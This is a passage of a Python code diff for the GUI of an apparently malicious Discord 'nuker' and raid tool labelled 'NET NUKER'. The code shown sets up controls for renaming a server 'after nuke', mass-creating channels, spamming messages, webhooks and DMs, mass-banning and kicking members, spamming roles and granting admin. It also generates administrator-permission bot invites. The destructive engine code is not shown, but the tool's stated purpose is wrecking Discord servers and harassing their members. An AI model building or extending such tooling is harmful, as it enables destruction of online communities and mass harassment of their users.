+        rlh = ctk.CTkFrame(rlc, fg_color="transparent")
+        rlh.pack(fill="x", padx=10, pady=(2, 0))
+        ctk.CTkButton(rlh, text="Clear", command=self._raid_clear_log, width=46,
+                      font=(FONT, 9), height=20, corner_radius=4,
+                      fg_color="transparent", hover_color=CARD2,
+                      text_color=DIM).pack(side="right")
+        self._raid_log_box = tk.Text(
+            rlc, bg=BG, fg=FG, font=(FONT, 9), insertbackground=FG,
+            relief="flat", bd=0, wrap="word", state="disabled",
+            selectbackground=BORDER2, padx=14, pady=8,
+            cursor="arrow", highlightthickness=0, height=10)
+        self._raid_log_box.pack(fill="x", padx=4, pady=(2, 8))
+        for tag, color in [("s", GREEN), ("e", RED), ("w", GOLD), ("i", CYAN),
+                           ("a", ORANGE), ("d", DIM), ("n", FG),
+                           ("ts", DIM2), ("sym", DIM)]:
+            self._raid_log_box.tag_configure(tag, foreground=color)
+
+    def _build_chat_panel(self):
+        panel = ctk.CTkFrame(self._body, fg_color=BG, corner_radius=0)
+        self._panels["chat"] = panel
+        panel.grid_rowconfigure(1, weight=1)
+        panel.grid_columnconfigure(0, weight=1)
+
+        top = ctk.CTkFrame(panel, fg_color=SURFACE, corner_radius=0)
+        top.grid(row=0, column=0, sticky="ew")
+        ti = ctk.CTkFrame(top, fg_color="transparent")
+        ti.pack(fill="x", padx=16, pady=10)
+        ctk.CTkLabel(ti, text="Chat", font=(FONT, 14, "bold"), text_color=GREEN).pack(side="left", padx=(0, 16))
+        ctk.CTkLabel(ti, text="Channel", font=(FONT, 9), text_color=DIM).pack(side="left", padx=(0, 6))
+        self._chat_channel_menu = ctk.CTkOptionMenu(
+            ti, values=["connect first"], command=self._on_chat_channel_pick,
+            font=(FONT, 10), dropdown_font=(FONT, 10), height=30, corner_radius=6,
+            width=240, fg_color=BG2, button_color=BORDER2, button_hover_color=PURP_DIM,
+            text_color=DIM, dropdown_fg_color=CARD, dropdown_hover_color=CARD2,
+            dropdown_text_color=FG, dynamic_resizing=False)
+        self._chat_channel_menu.pack(side="left", padx=(0, 6))
+        self._chat_channel_map = {}
+        self._chat_channel_id  = None
+        ctk.CTkButton(ti, text="↺", width=30, height=30, corner_radius=6,
+                      font=(FONT, 12), fg_color=CARD2, hover_color=PURP_DIM,
+                      text_color=GOLD, command=self._chat_refresh_channels).pack(side="left")
+        self._chat_channel_lbl = None
+        ctk.CTkFrame(panel, height=1, fg_color=BORDER, corner_radius=0).grid(
+            row=0, column=0, sticky="sew")
+
+        mf = ctk.CTkFrame(panel, fg_color=BG, corner_radius=0)
+        mf.grid(row=1, column=0, sticky="nsew")
+        self._chat_box = tk.Text(mf, bg=BG, fg=FG, font=(FONT, 10),
+                                  insertbackground=FG, relief="flat", bd=0, wrap="word",
+                                  state="disabled", selectbackground=BORDER2,
+                                  padx=16, pady=12, cursor="arrow", highlightthickness=0)
+        csb = ctk.CTkScrollbar(mf, command=self._chat_box.yview,
+                                button_color=BORDER2, button_hover_color=PURPLE_B)
+        self._chat_box.configure(yscrollcommand=csb.set)
+        csb.pack(side="right", fill="y", padx=(0, 4), pady=4)
+        self._chat_box.pack(fill="both", expand=True, padx=(4, 0), pady=4)
+        self._chat_box.tag_configure("author",  foreground=GOLD,     font=(FONT, 10, "bold"))
+        self._chat_box.tag_configure("time",    foreground=DIM2,     font=(FONT, 8))
+        self._chat_box.tag_configure("msg",     foreground=FG)
+        self._chat_box.tag_configure("sys",     foreground=CYAN,     font=(FONT, 9, "italic"))
+        self._chat_box.tag_configure("bot_msg", foreground=PURPLE_A)
+
+        ib = ctk.CTkFrame(panel, height=44, fg_color=SURFACE, corner_radius=0)
+        ib.grid(row=2, column=0, sticky="ew")
+        ib.grid_propagate(False)
+        ctk.CTkFrame(panel, height=1, fg_color=BORDER, corner_radius=0).grid(
+            row=2, column=0, sticky="new")
+        ii = ctk.CTkFrame(ib, fg_color="transparent")
+        ii.pack(fill="x", padx=10, pady=6)
+        self._chat_input = ctk.CTkEntry(
+            ii, placeholder_text="type a message…",
+            fg_color=BG2, border_color=BORDER2, border_width=1,
+            text_color=FG, font=(FONT, 11), height=28, corner_radius=6)
+        self._chat_input.pack(side="left", fill="x", expand=True, padx=(0, 8))
+        self._chat_input.bind("<Return>", lambda e: self._chat_send())
+        self._gold_btn(ii, "Send", self._chat_send, w=80).pack(side="right")
+
+    def _build_config_panel(self):
+        panel = ctk.CTkFrame(self._body, fg_color=BG, corner_radius=0)
+        self._panels["config"] = panel
+        panel.grid_rowconfigure(0, weight=1)
+        panel.grid_columnconfigure(0, weight=1)
+
+        outer = ctk.CTkFrame(panel, fg_color=BG, corner_radius=0)
+        outer.grid(row=0, column=0, sticky="nsew", padx=6, pady=6)
+        outer.grid_rowconfigure(1, weight=1)
+        outer.grid_columnconfigure(0, weight=1)
+
+        hdr = ctk.CTkFrame(outer, fg_color="transparent")
+        hdr.grid(row=0, column=0, sticky="ew", pady=(0, 6))
+        ctk.CTkLabel(hdr, text="CONFIGURATION", font=(FONT, 17, "bold"), text_color=GOLD).pack(side="left")
+        ctk.CTkLabel(hdr, text="  adjust timing, messages, and behaviour", font=(FONT, 9), text_color=DIM).pack(
+            side="left", padx=(8, 0))
+
+        sc = ctk.CTkScrollableFrame(outer, fg_color=BG, corner_radius=0,
+                                     scrollbar_button_color=BORDER2,
+                                     scrollbar_button_hover_color=PURPLE_B)
+        sc.grid(row=1, column=0, sticky="nsew")
+        sc.grid_columnconfigure((0, 1), weight=1)
+        self._cfg_entries = {}
+
+        sections = [
+            ("Server",      "Rename settings",         [
+                ("server_name",    "Server Name", "name after nuke"),
+                ("server_icon_url","Icon URL",    "URL for new icon")]),
+            ("Channels",    "Channel creation",        [
+                ("channel_prefix",   "Prefix",   "channel name prefix"),
+                ("num_channels",     "Count",    "number to create"),
+                ("create_batch_size","Batch",    "channels per batch"),
+                ("create_delay",     "Delay s",  "seconds between batches")]),
+            ("Messages",    "Spam message",            [
+                ("spam_message",             "Spam Message","message text"),
+                ("num_messages_per_channel", "Count/Ch",   "per channel"),
+                ("send_delay",               "Delay s",    "between sends")]),
+            ("Deletion",    "Deletion speed",          [
+                ("delete_batch_size","Batch",   "items per batch"),
+                ("delete_delay",    "Delay s",  "between batches")]),
+            ("Banning",     "Ban speed",               [
+                ("ban_batch_size","Batch",   "bans per batch"),
+                ("ban_delay",     "Delay s", "between bans")]),
+            ("Roles",       "Role spam",               [
+                ("role_spam_count",      "Count",     "roles to create"),
+                ("role_delete_batch_size","Del Batch","roles per batch"),
+                ("role_delete_delay",    "Del Delay s","between deletes")]),
+            ("DM/Webhooks", "DM and webhook messages", [
+                ("dm_message",       "DM Message",  "sent to each member"),
+                ("webhook_message",  "Webhook Msg", "sent via webhooks"),
+                ("webhook_spam_count","WH Count",   "number of msgs")]),
+        ]
+        row = 0
+        for sec_name, sec_desc, fields in sections:
+            sc_card = self._card(sc)
+            sc_card.grid(row=row, column=0, columnspan=2, sticky="ew", padx=4, pady=4)
+            sh = ctk.CTkFrame(sc_card, fg_color="transparent")
+            sh.pack(fill="x", padx=13, pady=(9, 4))
+            ctk.CTkLabel(sh, text=sec_name, font=(FONT, 10, "bold"), text_color=GOLD).pack(side="left")
+            ctk.CTkLabel(sh, text=f"  {sec_desc}",  font=(FONT, 8),          text_color=DIM).pack(
+                side="left", padx=(4, 0))
+            ff = ctk.CTkFrame(sc_card, fg_color="transparent")
+            ff.pack(fill="x", padx=12, pady=(0, 10))
+            ff.columnconfigure((0, 1), weight=1)
+            for fi, (key, label, hint) in enumerate(fields):
+                fr, fc = divmod(fi, 2)
+                cell = ctk.CTkFrame(ff, fg_color="transparent")
+                cell.grid(row=fr, column=fc, padx=4, pady=3, sticky="ew")
+                lr = ctk.CTkFrame(cell, fg_color="transparent")
+                lr.pack(fill="x")
+                ctk.CTkLabel(lr, text=label, font=(FONT, 9), text_color=FG).pack(side="left")
+                ctk.CTkLabel(lr, text=hint,  font=(FONT, 7), text_color=DIM).pack(side="right")
+                e = ctk.CTkEntry(cell, fg_color=BG2, border_color=BORDER2, border_width=1,
+                                 text_color=FG, font=(FONT, 10), height=30, corner_radius=6,
+                                 placeholder_text=hint)
+                e.pack(fill="x")
+                e.insert(0, str(self.cfg.get(key, "")))
+                self._cfg_entries[key] = e
+            row += 1
+
+        ec = self._card(sc)
+        ec.grid(row=row, column=0, columnspan=2, sticky="ew", padx=4, pady=4)
+        ei = ctk.CTkFrame(ec, fg_color="transparent")
+        ei.pack(fill="x", padx=12, pady=9)
+        ctk.CTkLabel(ei, text="Random Emojis in Channel Names", font=(FONT, 10), text_color=FG).pack(side="left")
+        self._emo_switch = ctk.CTkSwitch(ei, text="", width=44, fg_color=BORDER2,
+                                          progress_color=GOLD2, button_color=GOLD3,
+                                          button_hover_color=GOLD)
+        self._emo_switch.pack(side="right")
+        if self.cfg.get("use_random_emojis", True):
+            self._emo_switch.select()
+        row += 1
+
+        sf = ctk.CTkFrame(sc, fg_color="transparent")
+        sf.grid(row=row, column=0, columnspan=2, sticky="ew", padx=4, pady=(6, 4))
+        self._gold_btn(sf, "SAVE CONFIG", self._save_config).pack(fill="x")
+        row += 1
+
+        self._section(sc, "INVITES", BLUE, "")
+        ic = self._last_card
+        ic.grid(row=row, column=0, columnspan=2, sticky="ew", padx=4, pady=(4, 16))
+        ii = ctk.CTkFrame(ic, fg_color="transparent")
+        ii.pack(fill="x", padx=12, pady=(0, 12))
+
+        def _inv_row(parent, label, color, attr):
+            ctk.CTkLabel(parent, text=label, font=(FONT, 9, "bold"), text_color=color).pack(anchor="w", pady=(0, 1))
+            row = ctk.CTkFrame(parent, fg_color="transparent")
+            row.pack(fill="x", pady=(2, 0))
+            e = ctk.CTkEntry(row, placeholder_text="—", fg_color=BG2, border_color=BORDER,
+                             border_width=1, text_color=color, font=(FONT, 9), height=30,
+                             corner_radius=6, state="disabled")
+            e.pack(side="left", fill="x", expand=True, padx=(0, 4))
+            def _copy(entry=e):
+                entry.configure(state="normal")
+                url = entry.get().strip()
+                entry.configure(state="disabled")
+                if url:
+                    self.clipboard_clear()
+                    self.clipboard_append(url)
+                    self._log("copied  ok", "s")
+            ctk.CTkButton(row, text="Copy", command=_copy, font=(FONT, 9), height=30,
+                          corner_radius=6, width=50, fg_color=CARD2,
+                          hover_color=PURP_DIM, text_color=GOLD).pack(side="right")
+            setattr(self, attr, e)
+
+        _inv_row(ii, "Bot Admin Invite", BLUE,  "_bot_invite_url")
+        ctk.CTkFrame(ii, height=1, fg_color=BORDER, corner_radius=0).pack(fill="x", pady=8)
+        _inv_row(ii, "Server Invite",    GREEN, "_server_invite_url")
+
+    def _build_log(self, parent):
+        lc = self._card(parent)
+        lc.pack(fill="both", expand=True)
+
+        hdr = ctk.CTkFrame(lc, fg_color="transparent")
+        hdr.pack(fill="x", padx=10, pady=(8, 0))
+        ctk.CTkLabel(hdr, text="LIVE LOG", font=(FONT, 12, "bold"), text_color=FG).pack(side="left", padx=(6, 0))
+        self.target_lbl = ctk.CTkLabel(hdr, text="no target", font=(FONT, 9), text_color=DIM2)
+        self.target_lbl.pack(side="right", padx=(0, 4))
+        ctk.CTkButton(hdr, text="Clear", command=self._clear, width=50,
+                      font=(FONT, 9), height=22, corner_radius=4,
+                      fg_color="transparent", hover_color=CARD2,
+                      text_color=DIM).pack(side="right", padx=(0, 6))
+
+        self.log_box = tk.Text(lc, bg=BG, fg=FG, font=(FONT, 10), insertbackground=FG,
+                                relief="flat", bd=0, wrap="word", state="disabled",
+                                selectbackground=BORDER2, padx=12, pady=8,
+                                cursor="arrow", highlightthickness=0)
+        sb = ctk.CTkScrollbar(lc, command=self.log_box.yview,
+                               button_color=BORDER2, button_hover_color=PURPLE_B)
+        self.log_box.configure(yscrollcommand=sb.set)
+        sb.pack(side="right", fill="y", padx=(0, 4), pady=6)
+        self.log_box.pack(side="left", fill="both", expand=True, padx=(4, 0), pady=4)
+
+        for tag, color in [("s", GREEN), ("e", RED), ("w", GOLD), ("i", CYAN),
+                           ("a", ORANGE), ("d", DIM), ("n", FG),
+                           ("ts", DIM2), ("sym", DIM)]:
+            self.log_box.tag_configure(tag, foreground=color)
+
+        self._log("ready — enter token and connect", "i")
+
+    def _build_statusbar(self):
+        bar = ctk.CTkFrame(self, height=26, fg_color=SURFACE, corner_radius=0)
+        bar.grid(row=3, column=0, sticky="ew")
+        bar.grid_propagate(False)
+        ctk.CTkFrame(self, height=1, fg_color=GOLD2, corner_radius=0).grid(
+            row=3, column=0, sticky="new")
+
+        inner = ctk.CTkFrame(bar, fg_color="transparent")
+        inner.pack(fill="x", padx=12)
+
+        self._sb_uptime  = ctk.CTkLabel(inner, text="0:00:00",   font=(FONT, 8), text_color=DIM)
+        self._sb_actions = ctk.CTkLabel(inner, text="0 actions", font=(FONT, 8), text_color=DIM)
+        self._sb_log     = ctk.CTkLabel(inner, text="0 lines",   font=(FONT, 8), text_color=DIM)
+        for lbl in (self._sb_uptime, self._sb_actions, self._sb_log):
+            lbl.pack(side="left", padx=(0, 14))
+
+        self._stop_btn = ctk.CTkButton(
+            inner, text="STOP", width=54, height=20,
+            font=(FONT, 8, "bold"), corner_radius=4,
+            fg_color=PURP_DIM, hover_color=PURPLE_B,
+            text_color=RED, border_width=1, border_color="#5a2040",
+            command=self._stop_all)
+        self._stop_btn.pack(side="left", padx=(0, 14))
+        self._tip(self._stop_btn, "Cancel running actions  (Esc)")
+
+        for txt, cmd in [("Export", self._export_log), ("Copy", self._copy_log)]:
+            ctk.CTkButton(inner, text=txt, width=48, height=20, font=(FONT, 8),
+                          corner_radius=4, fg_color="transparent", hover_color=CARD2,
+                          text_color=DIM, command=cmd).pack(side="right", padx=(2, 0))
+
+    def _bind_scroll(self):
+        import sys as _sys
+        import tkinter as _tk
+        if _tk.TkVersion >= 9.0 and _sys.platform == "darwin":
+            self.bind_all("<TouchpadScroll>", self._on_touchpad_scroll, add="+")
+        self.bind_all("<MouseWheel>", self._on_mousewheel, add="+")
+        if _sys.platform == "linux":
+            self.bind_all("<Button-4>", lambda e: self._do_scroll(e, -3))
+            self.bind_all("<Button-5>", lambda e: self._do_scroll(e, 3))
+
+    def _find_scrollable(self, widget):
+        """Walk up from widget to find the nearest scrollable Canvas or Text."""
+        w = widget
+        try:
+            if isinstance(w, str):
+                w = self.nametowidget(w)
+        except Exception:
+            return None, None
+        while w is not None:
+            try:
+                wc = w.winfo_class()
+            except Exception:
+                return None, None
+            if wc == "Text":
+                return w, "text"
+            if wc == "Canvas":
+                try:
+                    if w.cget("scrollregion"):
+                        return w, "canvas"
+                except Exception:
+                    pass
+            parent = w.winfo_parent()
+            if not parent:
+                return None, None
+            try:
+                w = w.nametowidget(parent)
+            except Exception:
+                return None, None
+        return None, None
+
+    def _on_touchpad_scroll(self, event):
+        """Handle Tk 9.0 <TouchpadScroll> on macOS."""
+        w, wtype = self._find_scrollable(event.widget)
+        if w is None:
+            return
+        try:
+            _dx, dy = self.tk.call("tk::PreciseScrollDeltas", event.delta)
+            dy = float(dy)
+        except Exception:
+            return
+        if dy != 0:
+            units = int(dy / 12) if abs(dy) >= 12 else (1 if dy > 0 else -1)
+            w.yview_scroll(units, "units")
+        return "break"
+
+    def _on_mousewheel(self, event):
+        """Handle <MouseWheel> for Windows / older Tk / real mouse."""
+        import sys as _sys
+        if _sys.platform == "darwin":
+            delta = -event.delta
+        elif abs(event.delta) >= 120:
+            delta = int(-event.delta / 120)
+        else:
+            delta = -event.delta
+        self._do_scroll(event, delta)
+
+    def _do_scroll(self, event, delta):
+        w, wtype = self._find_scrollable(event.widget)
+        if w is None:
+            return
+        w.yview_scroll(delta, "units")
+
+    def _card(self, parent):
+        return ctk.CTkFrame(parent, fg_color=CARD, corner_radius=6,
+                            border_width=1, border_color=BORDER)
+
+    def _section(self, parent, title, accent, subtitle=""):
+        """Titled card with a left gold accent bar. Stored in self._last_card."""
+        c = self._card(parent)
+        self._last_card = c
+        f = ctk.CTkFrame(c, fg_color="transparent")
+        f.pack(fill="x", padx=8, pady=(4, 2))
+        ctk.CTkFrame(f, width=3, height=2, fg_color=GOLD2, corner_radius=2).pack(
+            side="left", fill="y", padx=(0, 8))
+        tf = ctk.CTkFrame(f, fg_color="transparent")
+        tf.pack(side="left")
+        ctk.CTkLabel(tf, text=title,    font=(FONT, 11, "bold"), text_color=accent).pack(anchor="w")
+        if subtitle:
+            ctk.CTkLabel(tf, text=subtitle, font=(FONT, 8),          text_color=DIM2).pack(anchor="w")
+        return c
+
+    def _gold_btn(self, parent, text, cmd, h=28, w=None):
+        kw = {"width": w} if w else {}
+        return ctk.CTkButton(
+            parent, text=text, command=cmd,
+            font=(FONT, 11, "bold"), height=h, corner_radius=8,
+            fg_color=GOLD2, hover_color=GOLD, text_color=BG,
+            border_width=0, **kw)
+
+    def _ghost_btn(self, parent, text, cmd, h=28):
+        return ctk.CTkButton(
+            parent, text=text, command=cmd,
+            font=(FONT, 10), height=h, corner_radius=8,
+            fg_color="transparent", hover_color=CARD2,
+            text_color=DIM, border_width=1, border_color=BORDER2)
+
+    def _accent_btn(self, parent, text, cmd, color):
+        rv = int(color[1:3], 16)
+        gv = int(color[3:5], 16)
+        bv = int(color[5:7], 16)
+        bg    = f"#{max(rv // 12, 0x12):02x}{max(gv // 12, 0x12):02x}{max(bv // 12, 0x12):02x}"
+        hover = f"#{max(rv //  7, 0x1a):02x}{max(gv //  7, 0x1a):02x}{max(bv //  7, 0x1a):02x}"
+        bord  = f"#{max(rv //  9, 0x14):02x}{max(gv //  9, 0x14):02x}{max(bv //  9, 0x14):02x}"
+        return ctk.CTkButton(
+            parent, text=text, anchor="w", command=cmd,
+            font=(FONT, 10, "bold"), height=28, corner_radius=6,
+            fg_color=bg, hover_color=hover, text_color=color,
+            border_width=1, border_color=bord)
+
+    def _tip(self, widget, text):
+        if not text:
+            return
+        tip = None
+        def show(e):
+            nonlocal tip
+            tip = tk.Toplevel(widget)
+            tip.wm_overrideredirect(True)
+            tip.wm_geometry(f"+{e.x_root + 14}+{e.y_root + 10}")
+            tip.configure(bg=CARD2)
+            tk.Label(tip, text=text, bg=CARD2, fg=GOLD3, font=(FONT, 8),
+                     padx=10, pady=5,
+                     highlightbackground=BORDER2, highlightthickness=1).pack()
+        def hide(e):
+            nonlocal tip
+            if tip:
+                tip.destroy()
+                tip = None
+        widget.bind("<Enter>", show, add="+")
+        widget.bind("<Leave>", hide, add="+")
+
+    def _start_uptime_tick(self):
+        e = int(time.time() - self._start_time)
+        self._sb_uptime.configure(text=f"{e // 3600}:{(e % 3600) // 60:02d}:{e % 60:02d}")
+        self.after(1000, self._start_uptime_tick)
+
+    def _log(self, msg, tag="n"):
+        ts  = time.strftime("%H:%M:%S")
+        sym = {"s": "+", "e": "x", "w": "!", "i": "*", "a": ">", "d": "-", "n": " "}.get(tag, " ")
+        self._log_lines += 1
+        def do():
+            self.log_box.configure(state="normal")
+            self.log_box.insert("end", f" {ts} ", "ts")
+            self.log_box.insert("end", f" [{sym}] ", "sym")
+            self.log_box.insert("end", f"{msg}\n", tag)
+            self.log_box.see("end")
+            self.log_box.configure(state="disabled")
+            self._sb_log.configure(text=f"{self._log_lines} lines")
+        self.after(0, do)
+
+    def _clear(self):
+        self.log_box.configure(state="normal")
+        self.log_box.delete("1.0", "end")
+        self.log_box.configure(state="disabled")
+
+    def _set_status(self, text, color):
+        def do():
+            self.status_dot.configure(text_color=color)
+            self.status_lbl.configure(text=text, text_color=color)
+        self.after(0, do)
+
+    def _export_log(self):
+        from tkinter import filedialog
+        path = filedialog.asksaveasfilename(
+            title="Export Log", defaultextension=".txt",
+            filetypes=[("Text", "*.txt"), ("All", "*.*")])
+        if path:
+            try:
+                with open(path, "w") as f:
+                    f.write(self.log_box.get("1.0", "end"))
+                self._log(f"log saved â†’ {path}", "s")
+            except Exception as ex:
+                self._log(f"export fail: {ex}", "e")
+
+    def _copy_log(self):
+        self.clipboard_clear()
+        self.clipboard_append(self.log_box.get("1.0", "end").strip())
+        self._log("log copied  ok", "s")
+
+    def _connect(self):
+        t = self.tok.get().strip()
+        if not t:
+            self._log("enter a token", "w")
+            return
+        self._log("connecting…", "i")
+        self._set_status("connecting…", GOLD)
+        self.selected_guild_id = None
+        for m in (self.server_menu, self.target_menu):
+            m.configure(values=["connecting…"], text_color=DIM)
+            m.set("connecting…")
+        self._update_target()
+        self.engine.on_ready_cb        = lambda: self.after(0, self._on_bot_ready)
+        self.engine.on_message_cb      = self._on_live_message
+        self.engine.on_guild_join_cb   = lambda g: self.after(0, self._on_guild_join,   g)
+        self.engine.on_guild_remove_cb = lambda g: self.after(0, self._on_guild_remove, g)
+        self.engine.on_disconnect_cb   = lambda: self.after(0, self._on_bot_disconnect)
+        self.engine.start(t)
+
+    def _disconnect(self):
+        self.engine.stop()
+        self.selected_guild_id = None
+        self._set_status("offline", RED)
+        for m in (self.server_menu, self.target_menu):
+            m.configure(values=["not connected"], text_color=DIM2)
+            m.set("not connected")
+        self._update_target()
+
+    def _on_bot_disconnect(self):
+        self.selected_guild_id = None
+        for m in (self.server_menu, self.target_menu):
+            m.configure(values=["not connected"], text_color=DIM2)
+            m.set("not connected")
+        self._update_target()
+
+    def _stop_all(self, _event=None):
+        stopped = False
+        if self.engine._async_task and not self.engine._async_task.done():
+            self.engine.cancel_action()
+            stopped = True
+        if self.raider._async_task and not self.raider._async_task.done():
+            self.raider.cancel_action()
+            stopped = True
+        if not stopped:
+            self._log("nothing running", "w")
+
+    def _on_bot_ready(self):
+        self._refresh_servers()
+        self._gen_bot_invite()
+
+    def _refresh_servers(self):
+        guilds = self.engine.get_guilds()
+        if not guilds:
+            for m in (self.server_menu, self.target_menu):
+                m.configure(values=["no servers"], text_color=RED)
+                m.set("no servers")
+            return
+        names = [n for _, n, _ in guilds]
+        self._guild_map     = {n: gid for gid, n, _  in guilds}
+        self._guild_members = {n: mc  for _,   n, mc in guilds}
+        for m in (self.server_menu, self.target_menu):
+            m.configure(values=names, text_color=FG)
+        if len(guilds) == 1:
+            self.server_menu.set(names[0])
+            self.target_menu.set(names[0])
+            self._on_server_select(names[0])
+        else:
+            self.server_menu.set("select server")
+            self.target_menu.set("select server")
+
+    def _on_server_select(self, name):
+        if name not in self._guild_map:
+            return
+        self.selected_guild_id = self._guild_map[name]
+        for m in (self.server_menu, self.target_menu):
+            m.set(name)
+            m.configure(text_color=GOLD)
+        self._log(f"target â†’ {name}", "i")
+        self._update_target()
+        self._gen_server_invite()
+        self._chat_refresh_channels()
+
+    def _on_guild_join(self, guild):
+        self._log(f"added to: {guild.name} ({guild.member_count} members)", "s")
+        self._refresh_servers()
+        if len(self.engine.get_guilds()) == 1:
+            self._on_server_select(guild.name)
+
+    def _on_guild_remove(self, guild):
+        self._log(f"removed from: {guild.name}", "w")
+        if self.selected_guild_id == guild.id:
+            self.selected_guild_id = None
+            self._update_target()
+        self._refresh_servers()
+        self._chat_refresh_channels()
+
+    def _on_target_select(self, name):
+        self._on_server_select(name)
+
+    def _update_target(self):
+        name = self.server_menu.get()
+        if self.selected_guild_id:
+            self.target_lbl.configure(text=name, text_color=GOLD)
+            self.tgt_id_lbl.configure(text=f"ID: {self.selected_guild_id}")
+            self.tgt_members_lbl.configure(
+                text=f"{self._guild_members.get(name, '?')} members")
+        else:
+            self.target_lbl.configure(text="no target", text_color=DIM2)
+            self.tgt_id_lbl.configure(text="ID: —")
+            self.tgt_members_lbl.configure(text="")
+
+    def _action(self, name):
+        if not self.engine.running:
+            self._log("connect first", "w")
+            return
+        if not self.selected_guild_id:
+            self._log("select a target server first", "w")
+            return
+        danger = ("nuke", "banall", "kick_all", "mass_dm", "mention_storm", "grant_admin", "corrupt")
+        if name in danger:
+            if not messagebox.askyesno("Confirm", f"Run {name.upper()}?\nThis cannot be undone."):
+                self._log(f"{name} cancelled", "w")
+                return
+        self._action_count += 1
+        self._sb_actions.configure(text=f"{self._action_count} actions")
+        self.engine.reload()
+        self.engine.run_action(name, self.selected_guild_id)
+
+    def _save_config(self):
+        ints   = {"num_channels", "num_messages_per_channel", "create_batch_size",
+                  "delete_batch_size", "ban_batch_size", "role_delete_batch_size",
+                  "role_spam_count", "webhook_spam_count"}
+        floats = {"create_delay", "send_delay", "delete_delay", "ban_delay", "role_delete_delay"}
+        for k, e in self._cfg_entries.items():
+            v = e.get().strip()
+            if k in ints:
+                try: v = int(v)
+                except: pass
+            elif k in floats:
+                try: v = float(v)
+                except: pass
+            self.cfg[k] = v
+        self.cfg["use_random_emojis"] = bool(self._emo_switch.get())
+        save_config(self.cfg)
+        self._log("settings saved  âœ“", "s")
+
+    def _gen_bot_invite(self):
+        if not (self.engine.running and self.engine.bot and self.engine.bot.user):
+            return
+        cid = str(self.engine.bot.user.id)
+        url = (f"https://discord.com/api/oauth2/authorize?client_id={cid}"
+               f"&permissions=8&scope=bot%20applications.commands")
+        self._bot_invite_url.configure(state="normal")
+        self._bot_invite_url.delete(0, "end")
+        self._bot_invite_url.insert(0, url)
+        self._bot_invite_url.configure(state="disabled")
+        self._log("bot invite generated", "s")
+
+    def _gen_server_invite(self):
+        if not (self.engine.running and self.engine.bot):
+            return
+        g = self.engine.bot.get_guild(self.selected_guild_id)
+        if not g:
+            return
+        async def _make():
+            for ch in g.text_channels:
+                if ch.permissions_for(g.me).create_instant_invite:
+                    inv = await ch.create_invite(max_age=0, max_uses=0, reason="NET NUKER")
+                    return str(inv)
+        def _show(fut):
+            try: url = fut.result()
+            except: return
+            if url:
+                def do():
+                    self._server_invite_url.configure(state="normal")
+                    self._server_invite_url.delete(0, "end")
+                    self._server_invite_url.insert(0, url)
+                    self._server_invite_url.configure(state="disabled")
+                    self._log(f"server invite â†’ {url}", "s")
+                self.after(0, do)
+        asyncio.run_coroutine_threadsafe(_make(), self.engine.loop).add_done_callback(_show)
+
+    def _copy_bot_invite(self):
+        self._bot_invite_url.configure(state="normal")
+        url = self._bot_invite_url.get().strip()
+        self._bot_invite_url.configure(state="disabled")
+        if url:
+            self.clipboard_clear()
+            self.clipboard_append(url)
+            self._log("copied  ok", "s")
+
+    def _copy_server_invite(self):
+        self._server_invite_url.configure(state="normal")
+        url = self._server_invite_url.get().strip()
+        self._server_invite_url.configure(state="disabled")
+        if url:
+            self.clipboard_clear()
+            self.clipboard_append(url)
+            self._log("copied  ok", "s")
+
+    def _on_chat_channel_pick(self, name):
+        if name not in self._chat_channel_map:
+            return
+        self._chat_channel_id = self._chat_channel_map[name]
+        self._chat_box.configure(state="normal")
+        self._chat_box.delete("1.0", "end")
+        self._chat_box.insert("end", f" Switched to #{name}\n", "sys")
+        self._chat_box.configure(state="disabled")
+        self._chat_fetch_history()
+
+    def _chat_refresh_channels(self):
+        if not (self.engine.running and self.engine.bot and self.selected_guild_id):
+            return
+        g = self.engine.bot.get_guild(self.selected_guild_id)
+        if not g:
+            return
+        self._chat_channel_map = {}
+        names = []
+        for ch in g.text_channels:
+            d = f"# {ch.name}"
+            self._chat_channel_map[d] = ch.id
+            names.append(d)
+        if names:
+            self._chat_channel_menu.configure(values=names, text_color=FG)
+            self._chat_channel_menu.set(names[0])
+            self._on_chat_channel_pick(names[0])
+        else:
+            self._chat_channel_menu.configure(values=["no channels"], text_color=RED)
+            self._chat_channel_menu.set("no channels")
+
+    def _chat_fetch_history(self):
+        if not self._chat_channel_id or not self.engine.running:
+            return
+        ch = self.engine.bot.get_channel(self._chat_channel_id)
+        if not ch:
+            return
+        async def _fetch():
+            msgs = []
+            async for m in ch.history(limit=50):
+                msgs.append(m)
+            msgs.reverse()
+            return msgs
+        def _display(fut):
+            try: msgs = fut.result()
+            except: return
+            def do():
+                self._chat_box.configure(state="normal")
+                self._chat_box.delete("1.0", "end")
+                for m in msgs:
+                    ts = m.created_at.strftime("%H:%M")
+                    self._chat_box.insert("end", f" {ts} ", "time")
+                    self._chat_box.insert("end", f"{m.author.display_name}: ", "author")
+                    self._chat_box.insert("end", f"{m.content}\n",
+                                          "bot_msg" if m.author.bot else "msg")
+                self._chat_box.see("end")
+                self._chat_box.configure(state="disabled")
+            self.after(0, do)
+        asyncio.run_coroutine_threadsafe(_fetch(), self.engine.loop).add_done_callback(_display)
+
+    def _chat_send(self):
+        msg = self._chat_input.get().strip()
+        if not msg:
+            return
+        if not (self.engine.running and self.engine.bot):
+            self._chat_append_sys("connect your bot first")
+            return
+        if not self._chat_channel_id:
+            self._chat_append_sys("select a channel first")
+            return
+        ch = self.engine.bot.get_channel(self._chat_channel_id)
+        if not ch:
+            self._chat_append_sys("channel not found")
+            return
+        self._chat_input.delete(0, "end")
+        async def _send():
+            try:
+                sent = await ch.send(msg)
+                ts = sent.created_at.strftime("%H:%M")
+                def do():
+                    self._chat_box.configure(state="normal")
+                    self._chat_box.insert("end", f" {ts} ", "time")
+                    self._chat_box.insert("end",
+                        f"{self.engine.bot.user.display_name}: ", "author")
+                    self._chat_box.insert("end", f"{msg}\n", "bot_msg")
+                    self._chat_box.see("end")
+                    self._chat_box.configure(state="disabled")
+                self.after(0, do)
+            except Exception as ex:
+                self.after(0, lambda: self._chat_append_sys(f"send fail: {ex}"))
+        asyncio.run_coroutine_threadsafe(_send(), self.engine.loop)
+
+    def _chat_append_sys(self, text):
+        self._chat_box.configure(state="normal")
+        self._chat_box.insert("end", f" {text}\n", "sys")
+        self._chat_box.see("end")
+        self._chat_box.configure(state="disabled")
+
+    def _on_live_message(self, message):
+        if not self._chat_channel_id:
+            return
+        if message.channel.id != self._chat_channel_id:
+            return
+        if message.author == self.engine.bot.user:
+            return
+        ts  = message.created_at.strftime("%H:%M")
+        a   = message.author.display_name
+        c   = message.content or ""
+        b   = message.author.bot
+        def do():
+            self._chat_box.configure(state="normal")
+            self._chat_box.insert("end", f" {ts} ", "time")
